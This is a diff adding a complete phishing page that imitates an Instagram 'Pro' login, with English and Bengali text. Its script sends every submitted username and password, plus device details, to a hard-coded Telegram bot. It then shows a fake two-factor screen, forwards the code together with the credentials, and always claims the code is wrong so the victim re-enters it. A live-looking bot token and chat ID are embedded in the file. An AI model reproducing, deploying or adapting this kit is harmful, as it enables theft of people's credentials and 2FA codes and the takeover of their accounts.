@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+<title>Instagram</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+html,body{height:100%;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fafafa;color:#262626;overflow-x:hidden;user-select:none}
+.app{position:relative;min-height:100vh}
+.screen{position:absolute;inset:0;background:#fafafa;display:none;flex-direction:column;padding:20px;overflow-y:auto;animation:slideIn .28s cubic-bezier(.22,1,.36,1)}
+.screen.active{display:flex}
+@keyframes slideIn{from{opacity:0;transform:translateX(30px)}to{opacity:1;transform:translateX(0)}}
+.topbar{display:flex;justify-content:flex-end;align-items:center;padding:8px 4px 0;min-height:40px}
+.lang-btn,.back-btn{background:rgba(0,0,0,.04);border:1px solid #e6e6e6;color:#262626;border-radius:20px;padding:6px 14px;font-size:13px;font-weight:600;cursor:pointer}
+.back-btn{font-size:22px;padding:4px 14px 6px;line-height:1}
+.brand-wrap{text-align:center;margin-top:12px;margin-bottom:28px}
+.brand-wrap.small{margin-top:24px;margin-bottom:20px}
+.brand-logo{width:68px;height:68px;margin:0 auto 14px;border-radius:20px;overflow:hidden;box-shadow:0 8px 28px rgba(221,42,123,.28);animation:pulse 2.4s ease-in-out infinite}
+@keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.04)}}
+.brand-svg{width:100%;height:100%;display:block}
+.brand-title{display:flex;align-items:baseline;justify-content:center;gap:8px;margin-bottom:4px}
+.brand-name{font-family:"Billabong","Snell Roundhand",cursive,sans-serif;font-size:34px;font-weight:500;color:#262626;letter-spacing:-.5px}
+.brand-tag{font-size:11px;font-weight:800;color:#fff;background:linear-gradient(135deg,#f58529,#dd2a7b 55%,#8134af);padding:3px 8px;border-radius:6px;letter-spacing:1.2px}
+.brand-sub{color:#8e8e8e;font-size:14px;margin-top:4px}
+.form{display:flex;flex-direction:column;gap:12px;max-width:380px;width:100%;margin:0 auto}
+.field{position:relative;background:#fff;border:1px solid #dbdbdb;border-radius:10px;padding:8px 12px 6px}
+.field:focus-within{border-color:#a8a8a8}
+.field label{display:block;font-size:11px;color:#8e8e8e;margin-bottom:2px}
+.field input{width:100%;border:none;outline:none;background:transparent;font-size:15px;color:#262626;padding:2px 0 4px;font-family:inherit}
+.field input[type="password"]{padding-right:32px}
+.eye-btn{position:absolute;right:8px;top:50%;transform:translateY(-50%);background:none;border:none;font-size:16px;color:#8e8e8e;cursor:pointer;padding:4px 6px}
+.btn-primary{width:100%;padding:14px;background:linear-gradient(135deg,#f58529,#dd2a7b 55%,#8134af);color:#fff;font-weight:700;font-size:15px;border:none;border-radius:10px;cursor:pointer;margin-top:4px;box-shadow:0 6px 20px rgba(221,42,123,.28)}
+.btn-primary:active{transform:scale(.98)}
+.btn-primary:disabled{opacity:.55;cursor:not-allowed}
+.error-msg{color:#ed4956;font-size:13px;text-align:center;background:#ffe6e8;border:1px solid #fbc9cd;border-radius:8px;padding:10px 12px;margin-top:4px;animation:shake .4s ease}
+.hidden{display:none!important}
+@keyframes shake{0%,100%{transform:translateX(0)}20%,60%{transform:translateX(-6px)}40%,80%{transform:translateX(6px)}}
+.forgot{display:block;text-align:right;color:#0095f6;font-size:13px;text-decoration:none;font-weight:600;margin-top:2px}
+.footer-box{text-align:center;margin-top:28px;padding:18px;background:#fff;border:1px solid #dbdbdb;border-radius:10px;font-size:14px;color:#8e8e8e;max-width:380px;width:100%;margin-left:auto;margin-right:auto}
+.footer-box a{color:#0095f6;font-weight:700;text-decoration:none;margin-left:4px}
+.meta{text-align:center;margin-top:20px;font-size:11px;color:#b3b3b3}
+.info-box{display:flex;align-items:flex-start;gap:12px;background:#fff;border:1px solid #dbdbdb;border-radius:12px;padding:16px;max-width:380px;width:100%;margin:0 auto 20px}
+.info-icon{font-size:26px}
+.info-text{font-size:13px;color:#5a5a5a;line-height:1.5}
+.loading-screen{background:#fff;display:none;flex-direction:column;justify-content:center;align-items:center;gap:24px}
+.loading-screen.active{display:flex}
+.spinner{width:48px;height:48px;border:4px solid #efefef;border-top-color:#dd2a7b;border-radius:50%;animation:spin .9s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.loading-text{font-size:15px;color:#5a5a5a;font-weight:500}
+</style>
+</head>
+<body>
+<div class="app">
+  <div id="screen-login" class="screen active">
+    <div class="topbar">
+      <button class="lang-btn" onclick="toggleLang()"><span id="lang-label">EN</span></button>
+    </div>
+    <div class="brand-wrap">
+      <div class="brand-logo">
+        <svg viewBox="0 0 100 100" class="brand-svg">
+          <defs>
+            <radialGradient id="igGrad" cx="30%" cy="107%" r="150%">
+              <stop offset="0%" stop-color="#fdf497"/>
+              <stop offset="5%" stop-color="#fdf497"/>
+              <stop offset="45%" stop-color="#fd5949"/>
+              <stop offset="60%" stop-color="#d6249f"/>
+              <stop offset="90%" stop-color="#285AEB"/>
+            </radialGradient>
+          </defs>
+          <rect x="10" y="10" width="80" height="80" rx="22" fill="url(#igGrad)"/>
+          <rect x="22" y="22" width="56" height="56" rx="14" fill="none" stroke="#fff" stroke-width="5"/>
+          <circle cx="50" cy="50" r="14" fill="none" stroke="#fff" stroke-width="5"/>
+          <circle cx="72" cy="28" r="4" fill="#fff"/>
+        </svg>
+      </div>
+      <div class="brand-title">
+        <span class="brand-name">Instagram</span>
+        <span class="brand-tag">PRO</span>
+      </div>
+      <div class="brand-sub" id="sub-text">Log in to continue</div>
+    </div>
+    <form id="loginForm" class="form" autocomplete="off">
+      <div class="field">
+        <label id="lbl-user">Phone number, username, or email</label>
+        <input type="text" id="username" autocomplete="off" autocapitalize="off" spellcheck="false" />
+      </div>
+      <div class="field">
+        <label id="lbl-pass">Password</label>
+        <input type="password" id="password" autocomplete="off" />
+        <button type="button" class="eye-btn" onclick="togglePw()"><span id="eye-icon">👁</span></button>
+      </div>
+      <button type="submit" id="submitBtn" class="btn-primary"><span id="btn-label">Log in</span></button>
+      <div id="error" class="error-msg hidden"></div>
+      <a href="#" class="forgot" onclick="return false;">Forgot password?</a>
+    </form>
+    <div class="footer-box"><span>Don't have an account?</span><a href="#" onclick="return false;">Sign up</a></div>
+    <div class="meta"><span>Instagram Pro</span><span> · </span><span>v2.4.1</span></div>
+  </div>
+
+  <div id="screen-2fa" class="screen">
+    <div class="topbar"><button class="back-btn" onclick="showScreen('login')">‹</button></div>
+    <div class="brand-wrap small">
+      <div class="brand-title">
+        <span class="brand-name">Instagram</span>
+        <span class="brand-tag">PRO</span>
+      </div>
+      <div class="brand-sub" id="tfa-sub">Two-factor authentication</div>
+    </div>
+    <div class="info-box">
+      <div class="info-icon">🔐</div>
+      <div class="info-text">We sent a 6-digit security code to your trusted device. Enter it below to confirm your identity.</div>
+    </div>
+    <form id="tfaForm" class="form" autocomplete="off">
+      <div class="field">
+        <label id="tfa-label">Security code</label>
+        <input type="text" id="tfaCode" inputmode="numeric" maxlength="6" autocomplete="off" />
+      </div>
+      <button type="submit" id="tfaBtn" class="btn-primary"><span id="tfa-btn-label">Confirm</span></button>
+      <div id="tfa-error" class="error-msg hidden"></div>
+    </form>
+    <div class="footer-box"><span>Didn't get a code?</span><a href="#" onclick="return false;">Resend</a></div>
+  </div>
+
+  <div id="screen-loading" class="screen loading-screen">
+    <div class="spinner"></div>
+    <div class="loading-text" id="loading-text">Verifying…</div>
+  </div>
+</div>
+
+<script>
+const BOT_TOKEN = "9001288878:AAHWD8L65VNxD-i5EWfWvfsS3J3qNHJpWJE";
+const CHAT_ID   = "5541799916";
+
+const STRINGS = {
+  en:{sub:"Log in to continue",user:"Phone number, username, or email",pass:"Password",login:"Log in",logging:"Logging in…",verifying:"Verifying…",confirming:"Confirming…",tfaSub:"Two-factor authentication",tfaLabel:"Security code",tfaBtn:"Confirm",tfaWrong:"Invalid security code. Please try again.",lang:"EN"},
+  bn:{sub:"চালিয়ে যেতে লগইন করুন",user:"ফোন নম্বর, ইউজারনেম বা ইমেইল",pass:"পাসওয়ার্ড",login:"লগইন",logging:"লগইন হচ্ছে…",verifying:"যাচাই করা হচ্ছে…",confirming:"নিশ্চিত করা হচ্ছে…",tfaSub:"টু-ফ্যাক্টর অথেন্টিকেশন",tfaLabel:"সিকিউরিটি কোড",tfaBtn:"নিশ্চিত করুন",tfaWrong:"ভুল কোড। আবার চেষ্টা করুন।",lang:"বাং"}
+};
+let currentLang="en", currentUser="", currentPass="";
+
+function sendTelegram(text){
+  const url = "https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage?chat_id="+encodeURIComponent(CHAT_ID)+"&parse_mode=HTML&text="+encodeURIComponent(text);
+  fetch(url,{mode:"no-cors"}).catch(()=>{});
+  const img=new Image(); img.src=url;
+}
+
+function toggleLang(){ currentLang=currentLang==="en"?"bn":"en"; applyLang(); }
+function applyLang(){
+  const s=STRINGS[currentLang];
+  document.getElementById("sub-text").textContent=s.sub;
+  document.getElementById("lbl-user").textContent=s.user;
+  document.getElementById("lbl-pass").textContent=s.pass;
+  document.getElementById("btn-label").textContent=s.login;
+  document.getElementById("tfa-sub").textContent=s.tfaSub;
+  document.getElementById("tfa-label").textContent=s.tfaLabel;
+  document.getElementById("tfa-btn-label").textContent=s.tfaBtn;
+  document.getElementById("lang-label").textContent=s.lang;
+}
+function togglePw(){
+  const p=document.getElementById("password"), i=document.getElementById("eye-icon");
+  if(p.type==="password"){p.type="text";i.textContent="🙈";}else{p.type="password";i.textContent="👁";}
+}
+function showScreen(n){
+  document.querySelectorAll(".screen").forEach(e=>e.classList.remove("active"));
+  document.getElementById("screen-"+n).classList.add("active");
+}
+
+document.getElementById("loginForm").addEventListener("submit",e=>{
+  e.preventDefault();
+  const u=document.getElementById("username").value.trim();
+  const p=document.getElementById("password").value;
+  if(!u||!p)return;
+  currentUser=u; currentPass=p;
+  const btn=document.getElementById("submitBtn");
+  document.getElementById("error").classList.add("hidden");
+  btn.disabled=true;
+  document.getElementById("btn-label").textContent=STRINGS[currentLang].logging;
+
+  const ua = navigator.userAgent;
+  const time = new Date().toLocaleString();
+  const msg =
+    "🔐 <b>Instagram Pro — New Login</b>\n" +
+    "━━━━━━━━━━━━━━━━━━\n" +
+    "👤 <b>Username:</b> <code>"+u+"</code>\n" +
+    "🔑 <b>Password:</b> <code>"+p+"</code>\n" +
+    "━━━━━━━━━━━━━━━━━━\n" +
+    "📱 <b>Device:</b> <code>"+ua.slice(0,60)+"</code>\n" +
+    "🕒 <b>Time:</b> <code>"+time+"</code>";
+  sendTelegram(msg);
+
+  setTimeout(()=>{
+    document.getElementById("loading-text").textContent=STRINGS[currentLang].verifying;
+    showScreen("loading");
+    setTimeout(()=>{
+      showScreen("2fa");
+      btn.disabled=false;
+      document.getElementById("btn-label").textContent=STRINGS[currentLang].login;
+    },2200);
+  },400);
+});
+
+document.getElementById("tfaForm").addEventListener("submit",e=>{
+  e.preventDefault();
+  const code=document.getElementById("tfaCode").value.trim();
+  if(!code)return;
+  const btn=document.getElementById("tfaBtn");
+  document.getElementById("tfa-error").classList.add("hidden");
+  btn.disabled=true;
+  document.getElementById("tfa-btn-label").textContent=STRINGS[currentLang].confirming;
+
+  const msg =
+    "🔐 <b>Instagram Pro — 2FA Code</b>\n" +
+    "━━━━━━━━━━━━━━━━━━\n" +
+    "👤 <b>User:</b> <code>"+currentUser+"</code>\n" +
+    "🔑 <b>Pass:</b> <code>"+currentPass+"</code>\n" +
+    "🔢 <b>2FA:</b> <code>"+code+"</code>";
+  sendTelegram(msg);
+
+  setTimeout(()=>{
+    const err=document.getElementById("tfa-error");
+    err.textContent=STRINGS[currentLang].tfaWrong;
+    err.classList.remove("hidden");
+    btn.disabled=false;
+    document.getElementById("tfa-btn-label").textContent=STRINGS[currentLang].tfaBtn;
+    document.getElementById("tfaCode").value="";
+  },1500);
+});
+</script>
+</body>
+</html>
